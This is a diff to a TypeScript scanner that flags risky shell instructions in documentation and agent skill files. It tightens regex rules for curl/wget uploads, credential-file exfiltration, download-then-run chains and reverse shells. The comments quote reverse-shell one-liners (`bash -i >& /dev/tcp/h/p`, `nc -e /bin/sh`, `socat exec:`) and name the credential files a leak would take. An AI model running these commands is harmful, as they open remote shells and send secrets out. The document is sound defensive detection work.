@@ -226,14 +226,17 @@ const DOC_FILENAMES = new Set([
 /**
  * True for a documentation file the line rules do not scan. A file that can
  * run (an execute bit, or a `#!` first line) is never one, whatever its name
- * (#999): `sh scripts/setup.txt` runs it as a script.
+ * (#999): `sh scripts/setup.txt` runs it as a script. The execute bit alone
+ * does not count for SKILL.md: it is the file the agent reads, never run, and
+ * archives often mark every file 0755.
  */
 export function isDocFile(
   relPath: string,
   file?: Pick<FileContent, "content" | "executable">,
 ): boolean {
-  if (file?.executable || /^\uFEFF?#!/.test(file?.content ?? "")) return false;
   const basename = relPath.split("/").pop()!;
+  if (/^\uFEFF?#!/.test(file?.content ?? "")) return false;
+  if (file?.executable && basename.toLowerCase() !== "skill.md") return false;
   if (DOC_FILENAMES.has(basename)) return true;
   const ext = basename.includes(".")
     ? `.${basename.split(".").pop()!.toLowerCase()}`
@@ -515,17 +518,39 @@ const RUNS_STDIN = String.raw`${CMD_PREFIX}(?:${SHELL_NAME}\b|${INTERPRETER})`;
 /** A downloader with at least one argument. */
 const FETCH_CMD = String.raw`\b(?:curl|wget)(?:\s+[^\s|\\]+)+\s*\|\s*`;
 
-/** A curl/wget upload flag, its value attached or not. */
-const UPLOAD_FLAG = String.raw`(?:^|\s)(?:-d|--data(?:-binary|-raw|-urlencode|-ascii)?|-F|--form(?:-string)?|-T|--upload-file|--post-data|--post-file|--body-data|--body-file)(?=[\s=@"']|$)`;
+/**
+ * A curl upload flag, its value attached or not. wget's short `-d` and `-T`
+ * are debug and timeout, so only its `--post-*` / `--body-*` flags upload.
+ */
+const UPLOAD_FLAG: Record<"curl" | "wget", RegExp> = {
+  curl: /(?:^|\s)(?:-d|--data(?:-binary|-raw|-urlencode|-ascii)?|-F|--form(?:-string)?|-T|--upload-file)(?=[\s=@"']|$)/,
+  wget: /(?:^|\s)--(?:post|body)-(?:data|file)(?=[\s=@"']|$)/,
+};
 /** A key or credential file an upload can name. */
 const CREDENTIAL_FILE =
   /\.ssh\b|\bid_(?:rsa|dsa|ecdsa|ed25519)\b|(?:^|[\s/@"'=~:])\.(?:env|aws|netrc|git-credentials|pgpass)\b|\bcredentials\b|\.kube\/config\b|\.docker\/config\.json\b/;
-const UPLOAD = String.raw`^(?=.*\b(?:curl|wget)\b)(?=.*${UPLOAD_FLAG})`;
+/**
+ * Whether a curl/wget command on `line` uploads: an upload flag after the
+ * downloader in the same command, not after a `|`, `;` or `&`. `gh api -F`
+ * or a `-d` elsewhere on the line is not curl's, and `curl -G -d …` sends
+ * its data as a GET query. Linear: one split, one search per command.
+ */
+function uploads(line: string): boolean {
+  for (const command of line.split(/[|;&\n]/)) {
+    const at = command.search(/\b(?:curl|wget)\b/);
+    if (at < 0) continue;
+    const rest = command.slice(at);
+    const tool = rest.startsWith("curl") ? "curl" : "wget";
+    if (tool === "curl" && /(?:^|\s)(?:-G|--get)(?=\s|$)/.test(rest)) continue;
+    if (UPLOAD_FLAG[tool].test(rest)) return true;
+  }
+  return false;
+}
 
 /** A runner and the file it runs: `bash /tmp/i.sh`, `chmod +x a`. */
-const RUN_FILE = String.raw`(?:^|[\s;&|({\x60]|\$\()(?:sudo\s+(?:-\S+\s+)*)?(?:${SHELL_NAME}|source|\.|python[\d.]*|node|perl|ruby|php|pwsh|powershell(?:\.exe)?|chmod\s+(?:[ugoa]*\+[rwX]*x[rwX]*|[0-7]?[1357][0-7]{2}))(?:\s+-[-\w]*)*\s+["']?([^\s"';&|<>()]+)`;
+const RUN_FILE = String.raw`(?:^|[\s;&|({\x60]|\$\()(?:sudo\s+(?:-\S+\s+)*)?(?:${SHELL_NAME}|source|\.|python[\d.]*|node|perl|ruby|php|pwsh|powershell(?:\.exe)?|chmod\s+(?:[ugoa]*\+[rwX]*x[rwX]*|[0-7]?[1357][0-7]{2}))(?:\s+-[-\w]*)*\s+["']?([^\s"'\x60;&|<>()]+)`;
 /** A path run as a command: `./setup.sh`, `&& /tmp/a`, `& .\x.ps1`. */
-const RUN_PATH = String.raw`(?:^|[;&|({\x60]|\$\(|\b(?:then|do|sudo)\b)\s*["']?((?:\.{1,2}|~|\$\{?\w+\}?)?[\\/][^\s"';&|<>()]*)["']?(?=\s|$|[;&|)\x60])`;
+const RUN_PATH = String.raw`(?:^|[;&|({\x60]|\$\(|\b(?:then|do|sudo)\b)\s*["']?((?:\.{1,2}|~|\$\{?\w+\}?)?[\\/][^\s"'\x60;&|<>()]*)["']?(?=\s|$|[;&|)\x60])`;
 const RUN_FILE_G = new RegExp(RUN_FILE, "g");
 const RUN_PATH_G = new RegExp(RUN_PATH, "g");
 
@@ -540,9 +565,23 @@ function baseName(path: string): string {
 }
 
 /**
+ * A path's base name without the sentence punctuation that can follow it in
+ * prose (`` `/dev/null`. ``, `i.sh,`).
+ */
+function fileName(path: string): string {
+  return baseName(path).replace(/[.,:]+$/, "");
+}
+
+/** A shell's `-n`: it reads the script and runs nothing (`bash -n i.sh`). */
+const SYNTAX_CHECK = new RegExp(
+  String.raw`(?:^|[^\w.-])${SHELL_NAME}(?:\s+-[-\w]*)*?\s+-[A-Za-z]*n[A-Za-z]*\s`,
+);
+
+/**
  * Base names of the files a curl/wget line in `content` saves: `-o f`,
  * `--output f`, wget `-O f`, curl `-O URL` / a bare `wget URL` (the URL's
- * name), or `> f`. A later `bash f`, `chmod +x f` or `./f` runs a download.
+ * name), or `> f` after a space (not a prose `->` or a `<path>/f`
+ * placeholder). A later `bash f`, `chmod +x f` or `./f` runs a download.
  */
 function downloadedFiles(content: string): ReadonlySet<string> {
   const names = new Set<string>();
@@ -551,20 +590,20 @@ function downloadedFiles(content: string): ReadonlySet<string> {
     if (!/\b(?:curl|wget)\b/.test(line)) continue;
     const saved: string[] = [];
     for (const m of line.matchAll(
-      /(?:^|\s)(?:-[A-Za-z]*[oO]|--output(?:-document)?)(?:\s+|=)?(["']?)([^\s"';&|<>()]+)\1/g,
+      /(?:^|\s)(?:-[A-Za-z]*[oO]|--output(?:-document)?)(?:\s+|=)?(["']?)([^\s"'\x60;&|<>()]+)\1/g,
     ))
       saved.push(m[2]!);
     for (const m of line.matchAll(
-      /(?:^|[^\d&>])>{1,2}\s*(["']?)([^\s"';&|<>()]+)\1/g,
+      /(?:^|[\s"')])>{1,2}\s*(["']?)([^\s"'\x60;&|<>()]+)\1/g,
     ))
       saved.push(m[2]!);
     if (saved.length === 0 && /\bwget\b/.test(line)) {
-      for (const m of line.matchAll(/https?:\/\/[^\s"'<>|;)]+/g))
+      for (const m of line.matchAll(/https?:\/\/[^\s"'\x60<>|;)]+/g))
         saved.push(m[0]);
     }
     for (const path of saved) {
-      const name = baseName(path);
-      if (name !== "" && name !== "-" && name !== "null") names.add(name);
+      const name = fileName(path);
+      if (/\w/.test(name) && name !== "null") names.add(name);
     }
   }
   return names;
@@ -575,7 +614,8 @@ function runsDownload(line: string, context: FileScanContext): boolean {
   if (context.downloads.size === 0) return false;
   for (const re of [RUN_FILE_G, RUN_PATH_G]) {
     for (const m of line.matchAll(re)) {
-      if (context.downloads.has(baseName(m[1]!))) return true;
+      if (re === RUN_FILE_G && SYNTAX_CHECK.test(m[0])) continue;
+      if (context.downloads.has(fileName(m[1]!))) return true;
     }
   }
   return false;
@@ -600,11 +640,13 @@ export const INSTRUCTION_RULES: readonly InstructionRule[] = [
       /\b(?:iex|Invoke-Expression)\s*\(?\s*(?:\(\s*)?(?:iwr|irm|Invoke-WebRequest|Invoke-RestMethod|New-Object\s+(?:System\.)?Net\.WebClient)\b/i,
   },
   // A download run through process substitution: `source <(curl …)`,
-  // `. <(wget …)`, `bash <(curl …)`.
+  // `. <(wget …)`, `/bin/bash <(curl …)`, `bash < <(curl …)`, and inside a
+  // string (`os.system('bash <(curl …)')`). The last alternative is the rule
+  // c1cd7d4 had, kept verbatim so no line it flagged is lost.
   {
     kind: "shell",
     pattern: new RegExp(
-      String.raw`(?:^|[\s;&|({\x60])(?:source|\.|${SHELL_NAME}|python[\d.]*|node|perl|ruby)\s+(?:-\S+\s+)*<\(\s*(?:sudo\s+)?(?:curl|wget)\b`,
+      String.raw`(?<![\w.-])(?:source|\.|${SHELL_NAME}|python[\d.]*|node|perl|ruby)\s+(?:-\S+\s+)*(?:<\s*)?<\(\s*(?:sudo\s+)?(?:curl|wget)\b|\b(?:ba|z)?sh\s+<\(\s*(?:curl|wget)\b`,
     ),
   },
   // A file saved by curl/wget in this file, then run: `curl -o i.sh …` and
@@ -624,7 +666,8 @@ export const INSTRUCTION_RULES: readonly InstructionRule[] = [
     ),
   },
   // Reverse shells: `bash -i >& /dev/tcp/h/p 0>&1`, `nc -e /bin/sh h p`,
-  // `socat exec:'bash -li' tcp:h:p`.
+  // `sh -i 2>&1 | nc h p`, `bash -i <&3 >&3`, `socat exec:'bash -li'
+  // tcp:h:p`. `bash -i -c … 2>&1` only merges stderr.
   { kind: "shell", pattern: /\/dev\/(?:tcp|udp)\/\S/ },
   {
     kind: "shell",
@@ -633,7 +676,8 @@ export const INSTRUCTION_RULES: readonly InstructionRule[] = [
   {
     kind: "shell",
     pattern: new RegExp(
-      String.raw`\b${SHELL_NAME}\s+-i\b[^\n]*?(?:\d?>&|&>|<&)`,
+      // The lookahead fixes the first `sh -i`, so a long line is read once.
+      String.raw`^(?=([^\n]*?\b${SHELL_NAME}\s+-i\b))\1[^\n]*?(?:[<>]&\s*(?:[3-9]|\d{2,})\b|\|\s*(?:nc|ncat|netcat|telnet)\b)`,
     ),
   },
   { kind: "shell", pattern: /\bsocat\b[^\n]*\b(?:exec|system):/i },
@@ -641,10 +685,18 @@ export const INSTRUCTION_RULES: readonly InstructionRule[] = [
   // `curl -F f=@.env`, `cat ~/.aws/credentials | curl --data-binary @- …`.
   {
     kind: "exfil",
-    pattern: new RegExp(`${UPLOAD}(?=.*(?:${CREDENTIAL_FILE.source}))`),
+    pattern: new RegExp(
+      String.raw`^(?=.*\b(?:curl|wget)\b)(?=.*(?:${CREDENTIAL_FILE.source}))`,
+    ),
+    requires: uploads,
   },
   // Any other upload: worth a look, not a verdict.
-  { kind: "upload", pattern: new RegExp(UPLOAD), unless: CREDENTIAL_FILE },
+  {
+    kind: "upload",
+    pattern: /\b(?:curl|wget)\b/,
+    unless: CREDENTIAL_FILE,
+    requires: uploads,
+  },
 ];
 
 const SHELL_DESCRIPTION =
